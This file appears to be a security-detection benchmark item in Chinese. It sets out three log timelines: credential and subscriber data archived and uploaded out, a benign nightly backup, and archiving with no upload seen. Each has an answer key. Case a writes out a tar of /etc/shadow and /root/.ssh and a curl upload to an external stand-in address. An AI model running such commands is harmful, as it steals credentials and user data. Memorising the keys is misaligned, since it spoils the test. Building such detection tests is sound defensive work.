@@ -1,0 +1,68 @@
+title: 打包配置文件
+asks: 分清打包、已发出、正常备份；没看到发出就不能说已经泄露
+attack: [T1560.001, T1048, T1552.004]
+split: dev
+host: udm-db-02
+clock: 2026-11-18 02:30
+target: {path: /var/tmp/host-conf-1118.tgz, type: archive}
+cases:
+  a:
+    title: 打包密码、私钥和用户数据并传到外部
+    answer: malicious
+    why: 打包内容是密码文件、私钥和用户数据导出，随后上传到外部地址并收到接收成功的回应，再删掉压缩包。
+    key:
+      - {fact: 打包了密码、私钥和用户数据, text: ['subscriber_1118.csv']}
+      - {fact: 上传到外部地址, text: ['203.0.113.140']}
+      - {fact: 对方确认收到, text: ['201 Created', 'HTTP 201']}
+    facts:
+      - {at: -6m, login: oamuser, from: 10.20.6.77, how: 密码, result: success}
+      - {at: 0s, run: 'sudo -i', as: oamuser, euid: root, id: shell}
+      - {at: 30s, run: 'tar czf /var/tmp/host-conf-1118.tgz /etc/shadow /root/.ssh /opt/udm/export/subscriber_1118.csv', as: root, id: tar, by: shell}
+      - {at: 33s, file: /var/tmp/host-conf-1118.tgz, did: create, by: tar, sha: target}
+      - {at: 80s, run: 'curl -sS -i -T /var/tmp/host-conf-1118.tgz -o /var/tmp/.r https://203.0.113.140/up/', as: root, id: curl, by: shell}
+      - {at: 80s, connect: '203.0.113.140:443', by: curl}
+      - {at: 85s, file: /var/tmp/.r, did: create, by: curl}
+      - {at: 9m, content: /var/tmp/.r, text: 'HTTP/1.1 201 Created'}
+      - {at: 2m, run: 'rm -f /var/tmp/host-conf-1118.tgz', as: root, id: rm, by: shell}
+      - {at: 2m, file: /var/tmp/host-conf-1118.tgz, did: delete, by: rm}
+  b:
+    title: 每晚的配置备份
+    answer: benign
+    why: 由定时任务启动的备份脚本打包，前两晚同一时间做了同样的事，目的地是内部备份服务器，脚本内容和实际命令一致。
+    trap: 打包 /etc、发到别的机器、再删除本地文件，动作顺序和窃取数据一样。
+    key:
+      - {fact: 由每晚的备份脚本执行, text: ['conf-backup.sh']}
+      - {fact: 发到内部备份服务器, text: ['10.20.9.12']}
+    facts:
+      - {at: -2d, run: '/bin/bash /usr/local/bin/conf-backup.sh', as: root, id: old2}
+      - {at: -2d, run: 'scp -q /var/tmp/host-conf-1116.tgz backup@10.20.9.12:/backup/udm-db-02/', as: root, by: old2}
+      - {at: -1d, run: '/bin/bash /usr/local/bin/conf-backup.sh', as: root, id: old1}
+      - {at: -1d, run: 'scp -q /var/tmp/host-conf-1117.tgz backup@10.20.9.12:/backup/udm-db-02/', as: root, by: old1}
+      - {at: 0s, run: '/usr/sbin/crond -n', as: root, id: cron}
+      - {at: 0s, run: '/bin/bash /usr/local/bin/conf-backup.sh', as: root, id: job, by: cron}
+      - {at: 1s, run: 'tar czf /var/tmp/host-conf-1118.tgz /etc /opt/udm/conf', as: root, id: tar, by: job}
+      - {at: 3s, file: /var/tmp/host-conf-1118.tgz, did: create, by: tar, sha: target}
+      - {at: 5s, run: 'scp -q /var/tmp/host-conf-1118.tgz backup@10.20.9.12:/backup/udm-db-02/', as: root, id: scp, by: job}
+      - {at: 5s, connect: '10.20.9.12:22', by: scp}
+      - {at: 9s, run: 'rm -f /var/tmp/host-conf-1118.tgz', as: root, id: rm, by: job}
+      - {at: 9s, file: /var/tmp/host-conf-1118.tgz, did: delete, by: rm}
+      - at: 9m
+        content: /usr/local/bin/conf-backup.sh
+        text: |
+          #!/bin/bash
+          F=/var/tmp/host-conf-$(date +%m%d).tgz
+          tar czf "$F" /etc /opt/udm/conf
+          scp -q "$F" backup@10.20.9.12:/backup/$(hostname)/ && rm -f "$F"
+  c:
+    title: 打包了密码、私钥和用户数据，没看到发出
+    answer: [suspicious, malicious]
+    why: 用人工登录的账号把密码文件、私钥和用户数据打包到临时目录，没有正常理由；但没有任何发出的记录，只能说在准备。
+    trap: 不能写成“数据已经泄露”。
+    key:
+      - {fact: 打包了密码、私钥和用户数据, text: ['subscriber_1118.csv']}
+    facts:
+      - {at: -6m, login: oamuser, from: 10.20.6.77, how: 密码, result: success}
+      - {at: 0s, run: 'sudo -i', as: oamuser, euid: root, id: shell}
+      - {at: 30s, run: 'tar czf /var/tmp/host-conf-1118.tgz /etc/shadow /root/.ssh /opt/udm/export/subscriber_1118.csv', as: root, id: tar, by: shell}
+      - {at: 33s, file: /var/tmp/host-conf-1118.tgz, did: create, by: tar, sha: target}
+      - {at: 60s, run: 'ls -l /var/tmp/host-conf-1118.tgz', as: root, by: shell}
